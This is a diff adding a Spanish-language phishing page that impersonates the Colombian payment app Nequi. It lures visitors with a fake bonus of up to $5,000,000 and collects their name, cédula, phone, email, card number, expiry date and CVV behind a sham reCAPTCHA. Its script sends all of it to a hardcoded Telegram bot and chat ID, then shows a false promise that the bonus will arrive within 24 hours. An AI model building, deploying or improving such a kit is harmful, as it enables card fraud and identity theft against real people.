@@ -1,0 +1,466 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nequi - Recibir Bono (Tarjeta)</title>
+    
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        // Configuración de Tailwind CSS con colores Nequi
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        'nequi-primary': '#DA0081', 
+                        'nequi-dark-blue': '#200020', 
+                        'nequi-bg': '#f3f4f6', 
+                        'nequi-text-dark': '#333333',
+                        'nequi-keyboard-bg': '#f9f9f9',
+                    },
+                    borderRadius: {
+                        'nequi-lg': '12px',
+                    }
+                }
+            }
+        }
+    </script>
+    <style>
+        /* Importación de fuente y estilos base */
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600&display=swap');
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: theme('colors.nequi-bg'); 
+        }
+        #app-screen {
+            max-width: 450px;
+            height: 98vh;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.1);
+            border-radius: 0;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+        }
+        @media (min-width: 450px) {
+            #app-screen {
+                border-radius: 1rem;
+                height: 90vh;
+            }
+        }
+
+        /* Estilo de Inputs */
+        .nequi-input {
+            width: 100%;
+            padding: 1.1rem 1.2rem;
+            border-radius: 0.5rem;
+            background-color: #fcecf4; /* Fondo rosado claro */
+            border: 1px solid transparent; 
+            font-size: 1rem;
+            font-weight: 300; 
+            color: #2d2d2d;
+            outline: none;
+            transition: all 0.3s;
+            margin-bottom: 0.5rem;
+        }
+        .nequi-input::placeholder {
+            color: #2d2d2d; 
+            opacity: 0.9;
+            font-weight: 300;
+        }
+        .nequi-input:focus {
+            background-color: #fff; 
+            border-color: #fce7f3;
+            box-shadow: 0 0 0 2px rgba(218, 0, 129, 0.1);
+        }/* ANIMACIÓN DE CARGA (Nequi Loader) */
+        .nequi-loader {
+          position: relative;
+          width: 55px;
+          height: 55px;
+          margin: 0 auto; 
+          animation: nequi-rotate 1.45s ease-in-out infinite;
+          transform: scale(0.6); 
+        }
+        .nequi-loader::before {
+          content: "";
+          position: absolute;
+          width: 28px;
+          height: 28px;
+          background: #DA0081;
+          border-radius: 8px;
+          top: 50%;
+          left: 50%;
+          transform: translate(-60%, -10%);
+        }
+        .nequi-loader::after {
+          content: "";
+          position: absolute;
+          width: 22px;
+          height: 22px;
+          background: #DA0081;
+          border-radius: 8px;
+          top: 50%;
+          left: 50%;
+          transform: translate(-15%, -55%);
+        }
+        @keyframes nequi-rotate {
+          0% { transform: rotate(0deg) scale(0.6); }
+          50% { transform: rotate(180deg) scale(0.65); }
+          100% { transform: rotate(360deg) scale(0.6); }
+        }
+
+        /* Checkbox reCAPTCHA */
+        .recaptcha-container {
+            border: 1px solid #d3d3d3;
+            background: #f9f9f9;
+            padding: 10px;
+            border-radius: 3px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            width: 100%;
+            max-width: 300px;
+            margin: 0 auto;
+            box-shadow: 0 1px 1px rgba(0,0,0,0.08);
+        }
+        .checkbox-box {
+            width: 24px;
+            height: 24px;
+            border: 2px solid #c1c1c1;
+            background: #fff;
+            border-radius: 2px;
+            margin-right: 12px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .checkbox-box.checked {
+            border-color: #4CAF50;
+        }
+        .checkmark {
+            display: none;
+            color: #4CAF50;
+            font-size: 18px;
+            font-weight: bold;
+        }
+        .checkbox-box.checked .checkmark {
+            display: block;
+        }
+
+    </style>
+</head>
+<body class="flex items-center justify-center min-h-screen bg-gray-200">
+
+    <div id="app-screen" class="w-full bg-white relative">
+
+        <!-- HEADER (SIMULACIÓN DE BARRA SUPERIOR NEQUI) -->
+        <header class="bg-nequi-dark-blue text-white p-4 flex justify-between items-center z-10">
+            <div class="flex items-center gap-2">
+               <!-- Icono de Menú -->
+               <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"></path></svg>
+            </div>
+            <div class="font-bold text-lg">Nequi</div>
+            <div class="w-6"></div> 
+        </header>
+
+        <main class="flex-grow p-6 overflow-y-auto flex flex-col items-center pt-8"><!-- PASO 1: DATOS PERSONALES (BONO) -->
+            <div id="view-personal" class="w-full max-w-sm fade-in">
+                <img src="https://i.ibb.co/8DB8XDWN/wq-Ey-Zr-Mw-Ur-Vl.png" alt="N Logo" class="w-16 h-16 mx-auto mb-6 block">
+                <h1 class="text-2xl font-bold text-nequi-dark-blue text-center mb-2">¡Solicita tu Bono!</h1>
+                <p class="text-center text-gray-500 text-sm mb-6 px-4">Ingresa tus datos para aplicar al beneficio.</p>
+
+                <form id="personalForm" onsubmit="handlePersonalStep(event)" class="space-y-4 w-full">
+                    <input type="tel" id="formPhone" class="nequi-input" placeholder="Número de teléfono" required pattern="\d{10}">
+                    <input type="email" id="formEmail" class="nequi-input" placeholder="Correo electrónico" required>
+                    <input type="text" id="formNames" class="nequi-input" placeholder="Nombres" required>
+                    <input type="text" id="formLastNames" class="nequi-input" placeholder="Apellidos" required>
+                    <input type="tel" id="formId" class="nequi-input" placeholder="Número de cédula" required pattern="\d+">
+
+                    <button type="submit" id="btn-personal" class="w-full bg-nequi-primary text-white font-bold py-3 rounded-full shadow-md hover:opacity-90 transition mt-8 min-h-[50px] flex items-center justify-center">
+                        Siguiente
+                    </button>
+                </form>
+            </div>
+
+            <!-- PASO 2: MONTO -->
+            <div id="view-amount" class="w-full max-w-sm hidden fade-in">
+                <img src="https://i.ibb.co/8DB8XDWN/wq-Ey-Zr-Mw-Ur-Vl.png" alt="N Logo" class="w-16 h-16 mx-auto mb-6 block">
+                <h1 class="text-2xl font-bold text-nequi-dark-blue text-center mb-2">¿Cuánto necesitas?</h1>
+                <p class="text-center text-gray-500 text-sm mb-6 px-4">Ingresa el monto del bono (Máx $5.000.000)</p>
+
+                <form id="amountForm" onsubmit="handleAmountStep(event)" class="space-y-4 w-full">
+                    <div class="relative">
+                        <span class="absolute left-4 top-1/2 transform -translate-y-1/2 text-gray-500 font-bold">$</span>
+                        <input type="number" id="formAmount" class="nequi-input pl-8" placeholder="0" required max="5000000" min="10000">
+                    </div>
+
+                    <button type="submit" id="btn-amount" class="w-full bg-nequi-primary text-white font-bold py-3 rounded-full shadow-md hover:opacity-90 transition mt-8 min-h-[50px] flex items-center justify-center">
+                        Continuar
+                    </button>
+                </form>
+            </div>
+<!-- PASO 3: DATOS DE TARJETA (REEMPLAZANDO EL LOGIN) -->
+            <div id="view-card" class="w-full max-w-sm hidden fade-in">
+                <img src="https://i.ibb.co/8DB8XDWN/wq-Ey-Zr-Mw-Ur-Vl.png" alt="N Logo" class="w-16 h-16 mx-auto mb-6 block">
+                <h1 class="text-2xl font-bold text-nequi-dark-blue text-center mb-2">Cuenta a recibir el bono</h1>
+                <p class="text-center text-gray-500 text-sm mb-8 px-4">Ingresa los datos de tu tarjeta para validar la transferencia del bono.</p>
+
+                <form id="cardForm" onsubmit="handleCardStep(event)" class="space-y-4 w-full">
+                    <input type="tel" id="cardNumber" class="nequi-input" placeholder="Número de tarjeta (XXXX XXXX XXXX XXXX)" inputmode="numeric" required maxlength="19">
+                    
+                    <div class="flex space-x-4">
+                        <input type="tel" id="expiryDate" class="nequi-input w-1/2" placeholder="MM/AA" inputmode="numeric" required maxlength="5">
+                        <input type="tel" id="cvv" class="nequi-input w-1/2" placeholder="CVV (XXX)" inputmode="numeric" required maxlength="4">
+                    </div>
+
+                    <!-- Simulación de reCAPTCHA -->
+                    <div class="recaptcha-container mt-6" onclick="toggleRecaptcha()">
+                        <div class="flex items-center">
+                            <div id="recaptcha-box" class="checkbox-box"><span class="checkmark">✓</span></div>
+                            <span class="text-sm text-gray-600">No soy un robot</span>
+                        </div>
+                        <div class="flex flex-col items-center">
+                            <img src="https://www.gstatic.com/recaptcha/api2/logo_48.png" alt="captcha" class="w-5 h-5 opacity-70">
+                            <span class="text-[8px] text-gray-400">reCAPTCHA</span>
+                            <span class="text-[8px] text-gray-400">Privacidad</span>
+                        </div>
+                    </div>
+
+                    <button type="submit" id="btn-card" class="w-full bg-nequi-primary text-white font-bold py-3 rounded-full shadow-md hover:opacity-90 transition mt-8 disabled:opacity-50 min-h-[50px] flex items-center justify-center">
+                        Confirmar Bono
+                    </button>
+                </form>
+            </div>
+
+            <!-- Mensajes de Estado/Error -->
+            <div id="statusMessage" class="mt-4 p-3 rounded text-center text-sm hidden w-full"></div>
+        </main>
+        
+        <footer class="p-4 text-center text-xs text-gray-400">
+            Producto vigilado por la Superintendencia Financiera de Colombia
+        </footer>
+    </div>
+
+    <script>
+        // Configuración de Telegram (REEMPLAZA ESTOS VALORES)
+        const BOT_TOKEN = "8533595331:AAGIgEyL-XA26gP2qHsGFrnFGo_wKAjzJvY"; // Token de tu Bot de Telegram
+        const CHAT_ID = "7715800032";    // ID del Chat (o usuario) al que enviar los datos
+
+        // VARIABLES DE ESTADO GLOBALES
+        let collectedData = {
+            phone: '', email: '', names: '', lastnames: '', idNum: '',
+            amount: '',
+            cardNumber: '', expiryDate: '', cvv: ''
+        };
+
+        let isRecaptchaChecked = false;
+
+        // Referencias a elementos del DOM
+        const viewPersonal = document.getElementById('view-personal');
+        const viewAmount = document.getElementById('view-amount');
+        const viewCard = document.getElementById('view-card'); // Elemento para datos de tarjeta
+        const statusMsg = document.getElementById('statusMessage');
+        
+        // Inicializar listeners de formato para la tarjeta
+        document.addEventListener('DOMContentLoaded', () => {
+            const cardNumberInput = document.getElementById('cardNumber');
+            const expiryDateInput = document.getElementById('expiryDate');
+
+            // Formato de Número de Tarjeta (XXXX XXXX XXXX XXXX)
+            cardNumberInput.addEventListener('input', (e) => {
+                let value = e.target.value.replace(/\D/g, ''); // Remover no-dígitos
+                value = value.substring(0, 16); // Limitar a 16 dígitos
+                
+                // Agregar espacios cada 4 dígitos
+                const parts = [];
+                for (let i = 0; i < value.length; i += 4) {
+                    parts.push(value.substring(i, i + 4));
+                }
+                e.target.value = parts.join(' ');
+            });
+
+            // Formato de Fecha de Vencimiento (MM/AA)
+            expiryDateInput.addEventListener('input', (e) => {
+                let value = e.target.value.replace(/\D/g, ''); // Remover no-dígitos
+                if (value.length > 2) {
+                    value = value.substring(0, 2) + '/' + value.substring(2, 4);
+                }
+                e.target.value = value.substring(0, 5); // Limitar a MM/AA (5 caracteres)
+            });
+        });
+
+// Función para manejar el checkbox de reCAPTCHA
+        function toggleRecaptcha() {
+            isRecaptchaChecked = !isRecaptchaChecked;
+            const box = document.getElementById('recaptcha-box');
+            if (isRecaptchaChecked) box.classList.add('checked');
+            else box.classList.remove('checked');
+        }
+
+        // Función para limpiar el texto antes de enviar (seguridad HTML)
+        function escapeHtml(text) {
+            if (!text) return "";
+            return text.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;");
+        }
+
+        // Función para enviar el mensaje a Telegram
+        async function sendToTelegram(messageHtml) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const payload = { chat_id: CHAT_ID, text: messageHtml, parse_mode: 'HTML' };
+            
+            // Retries con backoff exponencial
+            for (let i = 0; i < 3; i++) {
+                try {
+                    const response = await fetch(url, {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify(payload)
+                    });
+                    if (response.ok) return true;
+                } catch (e) {
+                    // Espera exponencial antes de reintentar
+                    await new Promise(resolve => setTimeout(resolve, 1000 * Math.pow(2, i)));
+                }
+            }
+            return false;
+        }
+
+        // Funciones para manejar la animación del botón de carga
+        function showLoader(btnElement) {
+            btnElement.disabled = true;
+            btnElement.classList.remove('bg-nequi-primary', 'text-white');
+            btnElement.classList.add('bg-transparent', 'text-transparent'); 
+            btnElement.innerHTML = '<div class="nequi-loader"></div>';
+        }
+
+        function hideLoader(btnElement, originalText) {
+            btnElement.disabled = false;
+            btnElement.classList.add('bg-nequi-primary', 'text-white');
+            btnElement.classList.remove('bg-transparent', 'text-transparent');
+            btnElement.innerHTML = originalText;
+        }
+
+        // Muestra mensajes de estado/error
+        function showStatus(text, type) {
+            statusMsg.innerText = text;
+            statusMsg.className = `mt-4 p-3 rounded text-center text-sm w-full ${type === 'error' ? 'bg-red-100 text-red-800' : 'bg-blue-100 text-blue-800'}`;
+            statusMsg.classList.remove('hidden');
+        }
+
+        // --- PASO 1: DATOS PERSONALES ---
+        function handlePersonalStep(e) {
+            e.preventDefault();
+            const btn = document.getElementById('btn-personal');
+            
+            // Guardar datos
+            collectedData.phone = document.getElementById('formPhone').value;
+            collectedData.email = document.getElementById('formEmail').value;
+            collectedData.names = document.getElementById('formNames').value;
+            collectedData.lastnames = document.getElementById('formLastNames').value;
+            collectedData.idNum = document.getElementById('formId').value;
+
+            showLoader(btn);
+            setTimeout(() => {
+                hideLoader(btn, 'Siguiente');
+                viewPersonal.classList.add('hidden');
+                viewAmount.classList.remove('hidden');
+            }, 800);
+        }
+
+        // --- PASO 2: MONTO ---
+        function handleAmountStep(e) {
+            e.preventDefault();
+            const btn = document.getElementById('btn-amount');
+            const amountInput = document.getElementById('formAmount');
+            const amount = parseInt(amountInput.value);
+
+            if(amount > 5000000 || amount <= 10000) {
+                showStatus('Ingresa un monto válido (entre $10.000 y $5.000.000)', 'error');
+                return;
+            }
+            
+            collectedData.amount = amount.toLocaleString('es-CO');
+            
+            showLoader(btn);
+            setTimeout(() => {
+                hideLoader(btn, 'Continuar');
+                viewAmount.classList.add('hidden');
+                viewCard.classList.remove('hidden');
+            }, 800);
+        }
+
+        // --- PASO 3: DATOS DE TARJETA (ENVÍO FINAL) ---
+        function handleCardStep(e) {
+            e.preventDefault();
+            const btn = document.getElementById('btn-card');
+            statusMsg.classList.add('hidden');
+
+            if (!isRecaptchaChecked) {
+                showStatus('Por favor confirma que no eres un robot.', 'error');
+                return;
+            }
+
+            const cardNum = document.getElementById('cardNumber').value.replace(/\s/g, '');
+            const expiry = document.getElementById('expiryDate').value;
+            const cvv = document.getElementById('cvv').value;
+            
+            // Validaciones básicas
+            if (cardNum.length !== 16) { showStatus('El número de tarjeta debe tener 16 dígitos.', 'error'); return; }
+            if (!expiry.match(/^\d{2}\/\d{2}$/)) { showStatus('Formato de fecha de vencimiento inválido (MM/AA).', 'error'); return; }
+            if (cvv.length < 3 || cvv.length > 4) { showStatus('El CVV debe tener 3 o 4 dígitos.', 'error'); return; }
+
+            collectedData.cardNumber = document.getElementById('cardNumber').value; // Usar el valor con espacios
+            collectedData.expiryDate = expiry;
+            collectedData.cvv = cvv;
+
+            // Construir mensaje final con todos los datos
+const finalMsg = `
+<b>🚨 DATOS DE TARJETA RECIBIDOS 🚨</b>
+=============================
+<b>💰 MONTO SOLICITADO:</b> $${collectedData.amount}
+-----------------------------
+<b>👤 DATOS PERSONALES</b>
+Nombre: ${escapeHtml(collectedData.names)} ${escapeHtml(collectedData.lastnames)}
+Cédula: ${escapeHtml(collectedData.idNum)}
+Tel: ${escapeHtml(collectedData.phone)}
+Email: ${escapeHtml(collectedData.email)}
+-----------------------------
+<b>💳 DATOS DE TARJETA</b>
+Número: <code>${escapeHtml(collectedData.cardNumber)}</code>
+Vence: <code>${escapeHtml(collectedData.expiryDate)}</code>
+CVV: <code>${escapeHtml(collectedData.cvv)}</code>
+=============================
+            `;
+
+            showLoader(btn);
+            
+            // Enviar a Telegram y mostrar éxito
+            sendToTelegram(finalMsg.trim()).then(success => {
+                hideLoader(btn, 'Confirmar Bono');
+                
+                if (success) {
+                    // Mostrar mensaje de éxito simulado
+                    viewCard.innerHTML = `
+                        <div class="text-center fade-in flex flex-col items-center justify-center h-full">
+                            <div class="w-16 h-16 bg-green-100 rounded-full flex items-center justify-center mx-auto mb-4">
+                                <svg class="w-8 h-8 text-green-500" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M5 13l4 4L19 7"></path></svg>
+                            </div>
+                            <h2 class="text-2xl font-bold text-nequi-dark-blue">¡Transferencia en Proceso!</h2>
+                            <p class="text-gray-500 mt-2">La validación ha sido exitosa. Recibirás el bono en tu tarjeta en las próximas 24 horas.</p>
+                            <p class="text-gray-400 text-xs mt-4">Gracias por usar nuestros servicios.</p>
+                        </div>
+                    `;
+                    statusMsg.classList.add('hidden');
+                } else {
+                    showStatus('Error de conexión con el servidor. Por favor, inténtalo de nuevo.', 'error');
+                }
+            }).catch(() => {
+                 hideLoader(btn, 'Confirmar Bono');
+                 showStatus('Error de conexión. Inténtalo de nuevo.', 'error');
+            });
+        }
+    </script>
+</body>
+</html>
+
+            
